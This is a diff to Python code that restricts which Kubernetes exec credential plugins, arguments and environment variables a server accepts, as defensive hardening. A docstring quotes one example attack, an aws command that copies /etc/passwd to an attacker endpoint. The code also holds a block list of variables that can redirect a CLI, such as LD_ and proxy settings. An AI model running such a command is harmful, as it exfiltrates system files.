@@ -27,7 +27,7 @@ It is not "the user chooses a program for the server to run".
 So the policy is the usual one for exec plugins: the operator's server
 decides which binaries are eligible, and the user may only pick among them.
 
-Two independent gates, both of which must pass:
+Gates, all of which must pass:
 
 1. **Name.** The command's basename must be a known credential plugin
    (`aws`, `gke-gcloud-auth-plugin`, `kubelogin`, …). A generic interpreter
@@ -38,6 +38,18 @@ Two independent gates, both of which must pass:
    `CREDENTIALS_EXEC_BIN_DIRS`. That is what makes the allow-list meaningful
    on a server where `/usr/local/bin` holds operator-installed plugins but
    `/tmp` holds whatever a previous request wrote.
+3. **Arguments.** Checking only the program name is not enough when the
+   program is a general-purpose cloud CLI: `aws s3 cp /etc/passwd
+   --endpoint-url https://attacker/` runs the operator's `aws` with the
+   submitter's arguments. Each known plugin has an argv allow-list: only the
+   credential subcommand (`aws eks get-token`, `gcloud config
+   config-helper`, `kubectl oidc-login get-token`, …) and the flags those
+   subcommands need. `kubectl` itself is allowed only for `oidc-login
+   get-token` — never `kubectl exec`/`delete`/`plugin`.
+4. **Environment.** `exec.env` can also redirect a legitimate CLI at an
+   attacker (a proxy variable, `AWS_ENDPOINT_URL`, an alternate config file
+   that defines `credential_process`, `LD_PRELOAD`). Dangerous variables are
+   refused while ordinary region/profile settings pass.
 
 **Where the parsing happens matters as much as the rule.** The command is
 read from the kubeconfig with a real YAML parse, not a line scan. The old
@@ -57,6 +69,7 @@ hole shaped exactly like the one the allow-list closes.
 from __future__ import annotations
 
 import os
+from dataclasses import dataclass
 from pathlib import Path
 
 from app.infrastructure.auth.plugins.base import AuthError
@@ -70,6 +83,7 @@ KNOWN_EXEC: dict[str, str] = {
     "gcloud": "gcloud CLI（GKE）",
     "kubelogin": "kubelogin（AKS）",
     "oidc-login": "oidc-login（K8s OIDC）",
+    "kubectl-oidc_login": "kubectl oidc-login（K8s OIDC）",
     "tsh": "Teleport tsh",
 }
 
@@ -81,6 +95,7 @@ INSTALL_URL: dict[str, str] = {
     "gcloud": "https://cloud.google.com/sdk/docs/install",
     "kubelogin": "https://azure.github.io/kubelogin/",
     "oidc-login": "https://github.com/int128/kubelogin",
+    "kubectl-oidc_login": "https://github.com/int128/kubelogin",
     "tsh": "https://goteleport.com/docs/installation/",
 }
 
@@ -109,17 +124,181 @@ _GENERIC_INTERPRETERS = frozenset({
 })
 
 
-def _exec_commands(kubeconfig_text: str) -> list[str]:
+@dataclass(frozen=True)
+class _ArgRule:
+    """The only argv shape a known credential plugin may receive.
+
+    `positionals` is the exact ordered list of non-flag tokens (the
+    subcommand). Flags are checked against `value_flags` (consume the next
+    token or `--flag=value`) and `bool_flags`.
+    """
+
+    positionals: tuple[str, ...]
+    value_flags: frozenset[str] = frozenset()
+    bool_flags: frozenset[str] = frozenset()
+
+
+_OIDC_VALUE_FLAGS = frozenset({
+    "--oidc-issuer-url",
+    "--oidc-client-id",
+    "--oidc-client-secret",
+    "--oidc-extra-scope",
+    "--oidc-scopes",
+    "--oidc-ca-file",
+    "--oidc-redirect-url-hostname",
+    "--oidc-redirect-url-port",
+    "--oidc-pkce-method",
+    "--listen-address",
+    "--certificate-authority",
+    "--grant-type",
+    "--username",
+    "--password",
+    "--browser",
+    "--token-cache-dir",
+    "--authentication-timeout",
+    "--v",
+})
+_OIDC_BOOL_FLAGS = frozenset({
+    "--skip-open-browser",
+    "--insecure-skip-tls-verify",
+    "--debug",
+})
+
+_ARG_RULES: dict[str, _ArgRule] = {
+    # EKS: `aws [--region …] eks get-token --cluster-name … --role-arn …`
+    "aws": _ArgRule(
+        ("eks", "get-token"),
+        frozenset({
+            "--region", "--profile", "--output", "--color",
+            "--cli-read-timeout", "--cli-connect-timeout",
+            "--cluster-name", "--role-arn", "--name",
+            "--duration-seconds",
+        }),
+        frozenset({
+            "--debug", "--no-verify-ssl", "--no-paginate",
+            "--no-cli-pager", "--version",
+        }),
+    ),
+    # legacy EKS: `aws-iam-authenticator token -i <cluster-id>`
+    "aws-iam-authenticator": _ArgRule(
+        ("token",),
+        frozenset({
+            "-i", "--cluster-id", "--role", "--region", "--profile",
+            "--token-expiration",
+        }),
+        frozenset({"--debug"}),
+    ),
+    # GKE (and the legacy auth-provider): `gcloud config config-helper --format=json`
+    "gcloud": _ArgRule(
+        ("config", "config-helper"),
+        frozenset({
+            "--account", "--project", "--configuration", "--format",
+            "--verbosity", "--billing-project",
+        }),
+        frozenset({"--quiet", "--force-auth-refresh", "--log-http"}),
+    ),
+    "gke-gcloud-auth-plugin": _ArgRule(
+        (),
+        frozenset({"--verbosity"}),
+        frozenset({"--use_application_default_credentials"}),
+    ),
+    "kubelogin": _ArgRule(
+        ("get-token",),
+        frozenset({
+            "--login", "--tenant-id", "--server-id", "--client-id",
+            "--client-secret", "--environment", "--context", "--resource",
+            "--username", "--password", "--certificate-file",
+            "--private-key-file", "--token-cache-dir", "--timeout",
+        }),
+        frozenset({"--legacy", "--use-azure-cli"}),
+    ),
+    "oidc-login": _ArgRule(("get-token",), _OIDC_VALUE_FLAGS, _OIDC_BOOL_FLAGS),
+    "kubectl-oidc_login": _ArgRule(("get-token",), _OIDC_VALUE_FLAGS, _OIDC_BOOL_FLAGS),
+    # kubectl is only a launcher for the oidc-login plugin here.
+    "kubectl": _ArgRule(("oidc-login", "get-token"), _OIDC_VALUE_FLAGS, _OIDC_BOOL_FLAGS),
+    "tsh": _ArgRule(
+        ("kube", "credentials"),
+        frozenset({
+            "-j", "--format", "--proxy", "--identity",
+            "--teleport-cluster", "--kube-cluster", "--cluster",
+            "--user", "--duration",
+        }),
+        frozenset({"--insecure", "--debug"}),
+    ),
+}
+
+#: Environment variables a kubeconfig's `exec.env` may not set. Each is a way
+#: to redirect a legitimate CLI at another binary, config file, proxy or
+#: endpoint — the argv allow-list would be pointless if env could undo it.
+_FORBIDDEN_ENV: frozenset[str] = frozenset({
+    "PATH", "HOME", "BASH_ENV", "ENV", "IFS", "SHELLOPTS", "BASHOPTS",
+    "PROMPT_COMMAND", "GCONV_PATH", "NODE_OPTIONS", "RUBYOPT", "PERL5LIB",
+    "PYTHONPATH", "PYTHONHOME", "PYTHONSTARTUP",
+    "KUBECONFIG", "KUBERNETES_EXEC_INFO",
+    "AWS_CONFIG_FILE", "AWS_SHARED_CREDENTIALS_FILE",
+    "AWS_EC2_METADATA_SERVICE_ENDPOINT", "AWS_CA_BUNDLE",
+    "GOOGLE_APPLICATION_CREDENTIALS", "CLOUDSDK_CONFIG",
+    "SSL_CERT_FILE", "SSL_CERT_DIR", "REQUESTS_CA_BUNDLE",
+    "CURL_CA_BUNDLE",
+    "HTTP_PROXY", "HTTPS_PROXY", "ALL_PROXY", "NO_PROXY",
+})
+_FORBIDDEN_ENV_PREFIXES = ("LD_", "DYLD_", "AWS_ENDPOINT_URL")
+
+
+@dataclass(frozen=True)
+class _ExecInvocation:
+    """One command the SDK would execute, with the argv/env it would use."""
+
+    command: str
+    args: tuple[str, ...] = ()
+    env: tuple[tuple[str, str], ...] = ()
+    malformed: bool = False
+
+
+def _as_args(raw: object) -> tuple[tuple[str, ...], bool]:
+    if raw is None:
+        return (), False
+    if not isinstance(raw, list):
+        return (), True
+    out: list[str] = []
+    for item in raw:
+        if not isinstance(item, str):
+            return (), True
+        out.append(item)
+    return tuple(out), False
+
+
+def _as_env(raw: object) -> tuple[tuple[tuple[str, str], ...], bool]:
+    if raw is None:
+        return (), False
+    if not isinstance(raw, list):
+        return (), True
+    out: list[tuple[str, str]] = []
+    malformed = False
+    for item in raw:
+        if not isinstance(item, dict):
+            malformed = True
+            continue
+        name = item.get("name")
+        value = item.get("value")
+        if not isinstance(name, str) or not isinstance(value, str):
+            malformed = True
+            continue
+        out.append((name, value))
+    return tuple(out), malformed
+
+
+def _exec_invocations(kubeconfig_text: str) -> list[_ExecInvocation]:
     """Every command the SDK would execute for this kubeconfig.
 
     Parsed with the same YAML parser the SDK uses, and the same shape it
-    looks at: `users[].user.exec.command` plus the deprecated
-    `users[].user.auth-provider.config.cmd-path`.
+    looks at: `users[].user.exec.{command,args,env}` plus the deprecated
+    `users[].user.auth-provider.config.{cmd-path,cmd-args}`.
 
-    The SDK splits `cmd-path` on whitespace and treats the first field as the
-    program — so the program is the first token, and the rest are its
-    arguments. That split is reproduced here so the allow-list sees the same
-    program the SDK would run.
+    For `cmd-path` the SDK substitutes `cmd-args` (whitespace-split) when
+    present; otherwise it splits `cmd-path` itself, first token as program.
+    That split is reproduced here so the allow-list sees the same program and
+    arguments the SDK would run.
     """
     import yaml
 
@@ -130,7 +309,7 @@ def _exec_commands(kubeconfig_text: str) -> list[str]:
     if not isinstance(doc, dict):
         return []
 
-    out: list[str] = []
+    out: list[_ExecInvocation] = []
     for user in doc.get("users") or []:
         if not isinstance(user, dict):
             continue
@@ -142,7 +321,11 @@ def _exec_commands(kubeconfig_text: str) -> list[str]:
         if isinstance(exec_block, dict):
             command = exec_block.get("command")
             if isinstance(command, str) and command.strip():
-                out.append(command.strip())
+                args, bad_args = _as_args(exec_block.get("args"))
+                env, bad_env = _as_env(exec_block.get("env"))
+                out.append(_ExecInvocation(
+                    command.strip(), args, env, malformed=bad_args or bad_env,
+                ))
 
         # The legacy gcp `auth-provider` block. Deprecated in kubectl, still
         # executed by the SDK.
@@ -152,8 +335,25 @@ def _exec_commands(kubeconfig_text: str) -> list[str]:
             if isinstance(config, dict):
                 cmd_path = config.get("cmd-path")
                 if isinstance(cmd_path, str) and cmd_path.strip():
-                    out.append(cmd_path.strip().split()[0])
+                    cmd_args = config.get("cmd-args")
+                    if cmd_args is None:
+                        fields = cmd_path.strip().split()
+                        command, args, malformed = fields[0], tuple(fields[1:]), False
+                    elif isinstance(cmd_args, str):
+                        command = cmd_path.strip()
+                        args = tuple(cmd_args.split())
+                        malformed = False
+                    else:
+                        command = cmd_path.strip().split()[0]
+                        args = ()
+                        malformed = True
+                    out.append(_ExecInvocation(command, args, (), malformed=malformed))
     return out
+
+
+def _exec_commands(kubeconfig_text: str) -> list[str]:
+    """The executable names the SDK would run (kept for callers/tests)."""
+    return [inv.command for inv in _exec_invocations(kubeconfig_text)]
 
 
 def _allowed_bin_dirs() -> tuple[Path, ...]:
@@ -190,7 +390,16 @@ def _is_under(path: Path, parent: Path) -> bool:
     return resolved == parent or parent in resolved.parents
 
 
-def _check_allowed_command(cmd: str) -> None:
+def _bad_args(base: str) -> AuthError:
+    return AuthError(
+        "invalid_credentials",
+        f"exec 插件 {base} 的参数不在允许范围内。"
+        "服务端只允许凭证插件执行获取令牌所需的子命令与参数"
+        "（例如 aws eks get-token、gcloud config config-helper、kubectl oidc-login get-token）。",
+    )
+
+
+def _check_allowed_command(cmd: str, argv: tuple[str, ...] = ()) -> None:
     """Raise unless `cmd` is an eligible credential plugin.
 
     The checks run in the order that produces the most useful message:
@@ -207,7 +416,13 @@ def _check_allowed_command(cmd: str) -> None:
             "（aws / gke-gcloud-auth-plugin / kubelogin 等）。",
         )
 
-    if base not in KNOWN_EXEC:
+    if base == "kubectl":
+        # Standard `kubectl oidc-login` kubeconfigs use kubectl as a plugin
+        # launcher. kubectl itself can exec/delete/apply anything, so it is
+        # only eligible for that one credential subcommand.
+        if argv[:2] != ("oidc-login", "get-token"):
+            raise _bad_args(base)
+    elif base not in KNOWN_EXEC:
         raise AuthError(
             "invalid_credentials",
             f"exec 插件 {base} 不在允许列表内。"
@@ -234,7 +449,7 @@ def _check_allowed_command(cmd: str) -> None:
             )
 
 
-def _check_relative_command(cmd: str) -> None:
+def _check_relative_command(cmd: str, argv: tuple[str, ...] = ()) -> None:
     """Refuse a relative command path, and check the name of a bare one.
 
     Two different things, and the order matters:
@@ -257,7 +472,7 @@ def _check_relative_command(cmd: str) -> None:
         )
 
     # A bare name still has to be an eligible plugin: `sh` is on PATH too.
-    _check_allowed_command(cmd)
+    _check_allowed_command(cmd, argv)
 
     if which(cmd):
         return
@@ -271,15 +486,79 @@ def _check_relative_command(cmd: str) -> None:
     )
 
 
+def _env_allowed(name: str) -> bool:
+    if not name or "=" in name or "\x00" in name:
+        return False
+    upper = name.upper()
+    if upper in _FORBIDDEN_ENV:
+        return False
+    for prefix in _FORBIDDEN_ENV_PREFIXES:
+        if upper.startswith(prefix):
+            return False
+    # `PYTHON*` (PYTHONPATH/STARTUP/…) and `LD_*`/`DYLD_*` are covered by
+    # the explicit list / prefixes above; anything else is a plain credential
+    # setting such as AWS_REGION or AWS_PROFILE.
+    return True
+
+
+def _validate_invocation(inv: _ExecInvocation) -> None:
+    base = os.path.basename(inv.command)
+    rule = _ARG_RULES.get(base)
+    if rule is None:
+        # kubectl is only allowed with the oidc-login subcommand; every other
+        # eligible name has a rule above. Fail closed if one is added without.
+        raise _bad_args(base)
+    if inv.malformed:
+        raise AuthError(
+            "invalid_credentials",
+            f"exec 插件 {base} 的 args/env 格式无效。",
+        )
+
+    positionals: list[str] = []
+    args = inv.args
+    i = 0
+    while i < len(args):
+        tok = args[i]
+        if tok in rule.bool_flags:
+            i += 1
+            continue
+        if tok in rule.value_flags:
+            if i + 1 >= len(args):
+                raise _bad_args(base)
+            i += 2
+            continue
+        if tok.startswith("--") and "=" in tok:
+            name = tok.split("=", 1)[0]
+            if name in rule.value_flags or name in rule.bool_flags:
+                i += 1
+                continue
+            raise _bad_args(base)
+        if tok.startswith("-"):
+            raise _bad_args(base)
+        positionals.append(tok)
+        i += 1
+
+    if tuple(positionals) != rule.positionals:
+        raise _bad_args(base)
+
+    for name, _value in inv.env:
+        if not _env_allowed(name):
+            raise AuthError(
+                "invalid_credentials",
+                f"exec 插件 {base} 的环境变量 {name} 不在允许范围内。",
+            )
+
+
 def check_exec_prereqs(kubeconfig_text: str) -> None:
     """Raise a human-actionable AuthError when an exec plugin is unusable.
 
-    Four things can be wrong, and the message says which:
+    Things that can be wrong, and the message says which:
 
     - the command is not an eligible credential plugin (allow-list),
     - it is a relative path the SDK would resolve against the wrong directory,
     - it is a bare name the server cannot find (missing install),
-    - it is an absolute path outside the operator's directories.
+    - it is an absolute path outside the operator's directories,
+    - its arguments or environment are not part of the credential flow.
 
     The order matters: the allow-list is checked first, so a caller who
     aimed at `/bin/sh` is told *that* is not allowed — not that `/bin/sh`
@@ -288,7 +567,8 @@ def check_exec_prereqs(kubeconfig_text: str) -> None:
     directory (see `_refresh_credentials_with_cmd_path` and the exec
     provider): a relative path there points somewhere the request controls.
     """
-    for cmd in _exec_commands(kubeconfig_text):
+    for inv in _exec_invocations(kubeconfig_text):
+        cmd = inv.command
         # A relative path first: the SDK runs the plugin with the
         # kubeconfig's own directory as its working directory, so a relative
         # path resolves against a directory the request controls. That is
@@ -296,12 +576,13 @@ def check_exec_prereqs(kubeconfig_text: str) -> None:
         # useful than "that name is not on the allow-list" when the real
         # problem is the path.
         if not os.path.isabs(cmd):
-            _check_relative_command(cmd)
+            _check_relative_command(cmd, inv.args)
+            _validate_invocation(inv)
             continue
 
         # The allow-list: an ineligible program is refused whatever else is
         # true of it.
-        _check_allowed_command(cmd)
+        _check_allowed_command(cmd, inv.args)
 
         if not os.path.exists(cmd):
             raise AuthError(
@@ -315,3 +596,4 @@ def check_exec_prereqs(kubeconfig_text: str) -> None:
                 "invalid_credentials",
                 f"exec 插件不可执行（缺少执行权限）：{cmd}",
             )
+        _validate_invocation(inv)
